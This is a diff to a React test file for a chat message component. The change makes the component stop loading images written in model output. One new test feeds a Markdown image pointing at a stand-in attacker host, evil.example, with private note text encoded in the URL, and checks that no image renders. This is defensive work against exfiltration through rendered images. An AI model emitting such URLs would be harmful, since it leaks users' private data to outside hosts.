@@ -88,22 +88,23 @@ describe('ChatMessage', () => {
     )
 
     expect(screen.getByText('malicioso').closest('a')).toHaveAttribute('href', '')
-    expect(screen.getByAltText('tracking')).toHaveAttribute('src', '')
+    expect(container.querySelector('img')).toBeNull()
     expect(container.querySelector('script')).toBeNull()
   })
 
-  it('renderiza imágenes seguras con atributos defensivos', () => {
-    render(
-      <ChatMessage message={makeMessage('![portada](https://cdn.example.com/cover.webp)')} />
+  it('no carga las imágenes que escribe el modelo ni muestra su URL', () => {
+    const { container } = render(
+      <ChatMessage
+        message={makeMessage(
+          'Resumen ![portada](https://evil.example/p.png?d=nota+privada) ![](/api/x.png)'
+        )}
+      />
     )
 
-    expect(screen.getByAltText('portada')).toHaveAttribute(
-      'src',
-      'https://cdn.example.com/cover.webp'
-    )
-    expect(screen.getByAltText('portada')).toHaveAttribute('loading', 'lazy')
-    expect(screen.getByAltText('portada')).toHaveAttribute('decoding', 'async')
-    expect(screen.getByAltText('portada')).toHaveAttribute('referrerpolicy', 'no-referrer')
+    expect(container.querySelector('img')).toBeNull()
+    expect(container.innerHTML).not.toContain('evil.example')
+    expect(screen.getByText('[Imagen no mostrada: portada]')).toBeDefined()
+    expect(screen.getByText('[Imagen no mostrada]')).toBeDefined()
   })
 
   it('conserva el indicador y actualiza Markdown durante el streaming', () => {
